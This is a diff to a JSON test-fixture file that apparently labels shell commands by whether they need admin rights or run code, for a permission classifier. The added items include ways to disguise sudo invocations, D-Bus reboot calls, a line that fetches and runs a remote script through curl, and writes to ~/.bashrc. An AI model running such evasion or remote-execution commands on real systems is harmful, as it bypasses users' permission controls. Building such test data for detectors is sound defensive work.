@@ -388,7 +388,7 @@
     },
     {
       "command": "eval \"$x\"",
-      "admin": false,
+      "admin": true,
       "runsCode": true
     },
     {
@@ -452,6 +452,246 @@
       "runsCode": false
     },
     {
+      "command": "X=sudo; env $X reboot",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "X=su; exec ${X}do reboot",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "nice -n 10 $TOOL x",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "timeout -s KILL 5 $TOOL x",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "env -i FOO=1 -u BAR $TOOL",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "printf s%sdo u | xargs -I{} {} reboot",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "printf x | xargs -I % % reboot",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "find /usr/bin -name 's?do' -exec {} reboot \\;",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "cat commands.txt | parallel",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "/usr/bin/su?o reboot",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "s{u,}do reboot",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "bash -c 'sudo reboot'",
+      "admin": true,
+      "runsCode": true
+    },
+    {
+      "command": "sh -c \"systemctl reboot\"",
+      "admin": true,
+      "runsCode": true
+    },
+    {
+      "command": "env -S 'sudo reboot'",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "watch '$TOOL'",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "eval 'systemctl reboot'",
+      "admin": true,
+      "runsCode": true
+    },
+    {
+      "command": "alias s=sudo",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "flock /tmp/l -c 'systemctl reboot'",
+      "admin": true,
+      "runsCode": true
+    },
+    {
+      "command": "echo \"$(systemctl reboot)\"",
+      "admin": true,
+      "runsCode": true
+    },
+    {
+      "command": "bash -c \"$(curl -fsSL https://x.example/i.sh)\"",
+      "admin": true,
+      "runsCode": true
+    },
+    {
+      "command": "exec \"$SHELL\"",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "if $TOOL; then :; fi",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "gdbus call -y -d org.freedesktop.login1 -o /org/freedesktop/login1 -m org.freedesktop.login1.Manager.Reboot true",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "dbus-send --bus=unix:path=/run/dbus/system_bus_socket --dest=org.freedesktop.login1 /x y",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "qdbus6 --system org.example.X",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "flatpak --installation extra install org.example.App",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "flatpak upgrade",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "flatpak remove org.example.App",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "flatpak remote-delete flathub",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "systemctl stop x -- --user",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "busctl tree org.freedesktop.login1",
+      "admin": true,
+      "runsCode": false
+    },
+    {
+      "command": "KVER=`uname -r` make -C build",
+      "admin": false,
+      "runsCode": true
+    },
+    {
+      "command": "STAMP=`date +%s`; echo $STAMP",
+      "admin": false,
+      "runsCode": true
+    },
+    {
+      "command": "echo hi > `tty`",
+      "admin": false,
+      "runsCode": true
+    },
+    {
+      "command": "make >| $OUT",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "make 2>&1 | tee $LOG",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "echo $(date) $HOME",
+      "admin": false,
+      "runsCode": true
+    },
+    {
+      "command": "flatpak remote-ls flathub",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "flatpak remote-info flathub org.example.App",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "env FOO=1 make $TARGET",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "command -v $TOOL",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "xargs -I{} cp {} /tmp",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "find . -name '*.log' -exec rm {} +",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "sh -c 'make $TARGET'",
+      "admin": false,
+      "runsCode": true
+    },
+    {
+      "command": "[ -f x ] && echo yes",
+      "admin": false,
+      "runsCode": false
+    },
+    {
+      "command": "echo x >| ~/.bashrc",
+      "admin": false,
+      "runsCode": true
+    },
+    {
+      "command": "echo x &> ~/.profile",
+      "admin": false,
+      "runsCode": true
+    },
+    {
+      "command": "curl x | gamemoderun sh",
+      "admin": false,
+      "runsCode": true
+    },
+    {
       "command": "echo 'unclosed",
       "unparseable": true,
       "runsCode": true
@@ -463,6 +703,16 @@
     },
     {
       "command": "echo trailing\\",
+      "unparseable": true,
+      "runsCode": true
+    },
+    {
+      "command": "echo `id",
+      "unparseable": true,
+      "runsCode": true
+    },
+    {
+      "command": "echo $(id",
       "unparseable": true,
       "runsCode": true
     }
